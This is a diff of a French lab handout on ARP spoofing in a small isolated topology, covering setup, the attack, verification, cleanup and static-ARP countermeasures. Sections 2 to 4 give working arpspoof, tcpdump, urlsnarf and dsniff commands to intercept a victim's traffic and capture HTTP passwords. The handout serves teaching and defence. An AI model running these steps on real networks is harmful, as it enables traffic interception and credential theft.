@@ -1,6 +1,19 @@
-# Connectivité de base
-#### RT-01 :
-```
+# TP - Attaque ARP Spoofing : Laboratoire Pratique
+
+## 🔧 Configuration Initiale du Réseau
+
+### Topologie
+
+- **RT-01** : Routeur (10.1.0.254/24)
+- **SW-01** : Switch (10.1.0.241/24)
+- **IT-01** : Machine IT (10.1.0.1/24)
+- **RED-01** : Machine Attaquante (10.1.0.100/24)
+
+### Configuration de Base
+
+**📌 RT-01 (Routeur)**
+
+```cisco
 en
 conf t
 hostname RT-01
@@ -28,8 +41,9 @@ end
 write memory
 ```
 
-#### SW-01 :
-```
+**📌 SW-01 (Switch)**
+
+```cisco
 en
 conf t
 hostname SW-01
@@ -64,8 +78,9 @@ end
 write memory
 ```
 
-#### IT-1 :
-```
+**📌 IT-01 (Machine Victime)**
+
+```bash
 auto eth0
 iface eth0 inet static
     address 10.1.0.1
@@ -74,8 +89,9 @@ iface eth0 inet static
     up echo nameserver 8.8.8.8 >> /etc/resolv.conf
 ```
 
-#### RED-1 :
-```
+**📌 RED-01 (Machine Attaquante)**
+
+```bash
 auto eth0
 iface eth0 inet static
     address 10.1.0.100
@@ -84,26 +100,24 @@ iface eth0 inet static
     up echo nameserver 8.8.8.8 >> /etc/resolv.conf
 ```
 
+---
 
-# Suite du TP
-  
-## **📋 Table des matières**
-  
-1. [État initial - Comprendre le réseau](#1-état-initial---comprendre-le-réseau)
-1. [Préparation de l’attaque](#2-préparation-de-lattaque)
-1. [Lancement de l’attaque](#3-lancement-de-lattaque)
-1. [Vérification et analyse](#4-vérification-et-analyse)
-1. [Nettoyage et retour à la normale](#5-nettoyage-et-retour-à-la-normale)
-1. [Protection et contre-mesures](#6-Protection-et-contre-mesures)
+## 📋 Table des Matières
 
+1. [État Initial - Comprendre le Réseau](#1-état-initial---comprendre-le-réseau)
+2. [Préparation de l'Attaque](#2-préparation-de-lattaque)
+3. [Lancement de l'Attaque](#3-lancement-de-lattaque)
+4. [Vérification et Analyse](#4-vérification-et-analyse)
+5. [Nettoyage et Retour à la Normale](#5-nettoyage-et-retour-à-la-normale)
+6. [Protection et Contre-mesures](#6-protection-et-contre-mesures)
 
------
+---
 
-## **1. État initial - Comprendre le réseau**
+## 1. État Initial - Comprendre le Réseau
 
-### **📸 Capturer l’état AVANT l’attaque**
+### 📸 Capturer l'État AVANT l'Attaque
 
-#### **Sur IT-01 :**
+#### Sur IT-01
 
 ```bash
 # Voir ma propre adresse MAC
@@ -119,7 +133,7 @@ arp -n > /tmp/arp_before.txt
 ping -c 2 1.1.1.1
 ```
 
-#### **Sur RED-01 :**
+#### Sur RED-01
 
 ```bash
 # Voir ma propre adresse MAC
@@ -130,7 +144,7 @@ ip addr show eth0 | grep ether
 arp -n > /tmp/arp_before.txt
 ```
 
-#### **Sur RT-01 :**
+#### Sur RT-01
 
 ```cisco
 ! Voir la table ARP du routeur
@@ -138,55 +152,55 @@ show ip arp
 ! Sauvegarder l'output pour comparaison
 ```
 
-### **📝 Ce que vous devez noter :**
+### 📝 Ce que Vous Devez Noter
 
-|Machine     |IP        |Adresse MAC      |
-|------------|----------|-----------------|
-|IT-01       |10.1.0.1  |aa:bb:cc:11:22:33|
-|RED-01      |10.1.0.100|aa:bb:cc:44:55:66|
-|RT-01 (f0/0)|10.1.0.254|ca:01:23:45:67:89|
+| Machine      | IP         | Adresse MAC       |
+| ------------ | ---------- | ----------------- |
+| IT-01        | 10.1.0.1   | aa:bb:cc:11:22:33 |
+| RED-01       | 10.1.0.100 | aa:bb:cc:44:55:66 |
+| RT-01 (f0/0) | 10.1.0.254 | ca:01:23:45:67:89 |
 
------
+---
 
-## **2. Préparation de l’attaque**
+## 2. Préparation de l'Attaque
 
-### **🔓 Activer le forwarding IP sur RED-01**
+### 🔓 Activer le Forwarding IP sur RED-01
 
 ```bash
 # Vérifier l'état actuel (0 = désactivé, 1 = activé)
 cat /proc/sys/net/ipv4/ip_forward
 
-# Activer le forwarding (normalement déja activé)
+# Activer le forwarding (normalement déjà activé)
 sysctl -w net.ipv4.ip_forward=1
 
 # Vérifier que c'est activé
 sysctl net.ipv4.ip_forward
 ```
 
-**⚡ Pourquoi c’est nécessaire ?**
+> **⚡ Pourquoi c'est nécessaire ?**
+>
+> - **Sans forwarding** : Les paquets interceptés sont bloqués → connexion coupée
+> - **Avec forwarding** : Les paquets sont relayés → connexion maintenue + interception
 
-- Sans forwarding : Les paquets interceptés sont bloqués → connexion coupée
-- Avec forwarding : Les paquets sont relayés → connexion maintenue + interception
+---
 
------
+## 3. Lancement de l'Attaque
 
-## **3. Lancement de l’attaque**
+### 🚀 Ouvrir 4 Terminaux sur RED-01
 
-### **🚀 Ouvrir 4 terminaux sur RED-01**
-
-#### **Terminal 1 - Empoisonner IT-01**
+#### Terminal 1 - Empoisonner IT-01
 
 ```bash
 # Dire à IT-01 que JE SUIS le routeur
-sudo arpspoof -i eth0 -t 10.1.0.1 10.1.0.254
+arpspoof -i eth0 -t 10.1.0.1 10.1.0.254
 ```
 
-**📍 Ce qui se passe :**
-
-```
-Toutes les 2 secondes, envoie à IT-01:
-"ARP Reply: 10.1.0.254 is-at [MAC de RED-01]"
-```
+> **📍 Ce qui se passe :**
+>
+> ```
+> Toutes les 2 secondes, envoie à IT-01:
+> "ARP Reply: 10.1.0.254 is-at [MAC de RED-01]"
+> ```
 
 **Output attendu :**
 
@@ -196,11 +210,11 @@ aa:bb:cc:44:55:66 ca:01:23:45:67:89 0806 42: arp reply 10.1.0.254 is-at aa:bb:cc
 [répète continuellement...]
 ```
 
-#### **Terminal 2 - Empoisonner RT-01**
+#### Terminal 2 - Empoisonner RT-01
 
 ```bash
 # Dire au routeur que JE SUIS IT-01
-sudo arpspoof -i eth0 -t 10.1.0.254 10.1.0.1
+arpspoof -i eth0 -t 10.1.0.254 10.1.0.1
 ```
 
 **Output attendu :**
@@ -210,34 +224,34 @@ aa:bb:cc:44:55:66 aa:bb:cc:11:22:33 0806 42: arp reply 10.1.0.1 is-at aa:bb:cc:4
 [répète continuellement...]
 ```
 
-#### **Terminal 3 - Capturer le trafic**
+#### Terminal 3 - Capturer le Trafic
 
 ```bash
 # Voir tout le trafic de IT-01
-sudo tcpdump -i eth0 -n host 10.1.0.1 -v
+tcpdump -i eth0 -n host 10.1.0.1 -v
 
 # Ou sauvegarder dans un fichier
-sudo tcpdump -i eth0 -n host 10.1.0.1 -w /tmp/capture.pcap
+tcpdump -i eth0 -n host 10.1.0.1 -w /tmp/capture.pcap
 ```
 
-#### **Terminal 4 - Analyser en temps réel**
+#### Terminal 4 - Analyser en Temps Réel
 
 ```bash
 # Option 1: Voir les URLs visitées
-sudo urlsnarf -i eth0
+urlsnarf -i eth0
 
 # Option 2: Voir les mots de passe (HTTP seulement)
-sudo dsniff -i eth0
+dsniff -i eth0
 
 # Option 3: Voir tout le trafic de manière lisible
-sudo tcpdump -i eth0 -A -s 0 'tcp port 80'
+tcpdump -i eth0 -A -s 0 'tcp port 80'
 ```
 
------
+---
 
-## **4. Vérification et analyse**
+## 4. Vérification et Analyse
 
-### **✅ Sur IT-01 - Vérifier que l’attaque fonctionne**
+### ✅ Sur IT-01 - Vérifier que l'Attaque Fonctionne
 
 ```bash
 # Voir la table ARP PENDANT l'attaque
@@ -247,14 +261,14 @@ arp -n
 diff /tmp/arp_before.txt <(arp -n)
 ```
 
-**🔴 Résultat AVANT l’attaque :**
+**🔴 Résultat AVANT l'attaque :**
 
 ```
 Address         HWtype  HWaddress           Flags Mask  Iface
 10.1.0.254      ether   ca:01:23:45:67:89   C           eth0
 ```
 
-**🔴 Résultat PENDANT l’attaque :**
+**🔴 Résultat PENDANT l'attaque :**
 
 ```
 Address         HWtype  HWaddress           Flags Mask  Iface
@@ -262,7 +276,7 @@ Address         HWtype  HWaddress           Flags Mask  Iface
                         ^^^ MAC de RED-01!
 ```
 
-### **🌐 Générer du trafic sur IT-01**
+### 🌐 Générer du Trafic sur IT-01
 
 ```bash
 # Test 1: Ping
@@ -279,7 +293,7 @@ wget http://www.google.com/robots.txt
 nslookup google.com
 ```
 
-### **👁 Ce que vous devez voir sur RED-01**
+### 👁 Ce que Vous Devez Voir sur RED-01
 
 **Dans Terminal 3 (tcpdump) :**
 
@@ -296,37 +310,37 @@ nslookup google.com
 10.1.0.1 - - [Date] "GET http://neverssl.com/ HTTP/1.1" - - "-" "curl/7.68.0"
 ```
 
------
+---
 
-## **5. Nettoyage et retour à la normale**
+## 5. Nettoyage et Retour à la Normale
 
-### **🛑 Arrêter l’attaque**
+### 🛑 Arrêter l'Attaque
 
 ```bash
 # Dans Terminal 1 et 2: Appuyer sur Ctrl+C pour arrêter arpspoof
 Ctrl+C
 ```
 
-### **🧹 Nettoyer les tables ARP**
+### 🧹 Nettoyer les Tables ARP
 
-#### **Sur IT-01 :**
+#### Sur IT-01
 
 ```bash
 # Méthode 1: Supprimer l'entrée empoisonnée
-sudo arp -d 10.1.0.254
+arp -d 10.1.0.254
 
 # Méthode 2: Forcer un refresh avec ping
 ping -c 1 10.1.0.254
 
 # Méthode 3: Clear complet de la table ARP
-sudo ip neigh flush all
+ip neigh flush all
 
 # Vérifier que c'est revenu à la normale
 arp -n
 # La MAC de 10.1.0.254 doit être celle du routeur
 ```
 
-#### **Sur RT-01 :**
+#### Sur RT-01
 
 ```cisco
 ! Nettoyer l'entrée ARP spécifique
@@ -339,29 +353,29 @@ clear arp-cache
 show ip arp
 ```
 
-#### **Sur RED-01 :**
+#### Sur RED-01
 
 ```bash
 # Désactiver le forwarding (optionnel)
-sudo sysctl -w net.ipv4.ip_forward=0
+sysctl -w net.ipv4.ip_forward=0
 ```
 
------
+---
 
-## **6. Protection et contre-mesures**
+## 6. Protection et Contre-mesures
 
-### **🛡 Entrées ARP statiques**
+### 🛡 Entrées ARP Statiques
 
-#### **Sur IT-01 :**
+#### Sur IT-01
 
 ```bash
 # Ajouter une entrée ARP statique pour le routeur
-sudo arp -s 10.1.0.254 ca:01:23:45:67:89
+arp -s 10.1.0.254 ca:01:23:45:67:89
 
 # Vérifier (note le flag "CM" = permanent)
 arp -n
 10.1.0.254      ether   ca:01:23:45:67:89   CM          eth0
 
 # Pour rendre permanent au reboot
-echo "10.1.0.254 ca:01:23:45:67:89" | sudo tee -a /etc/ethers
+echo "10.1.0.254 ca:01:23:45:67:89" | tee -a /etc/ethers
 ```
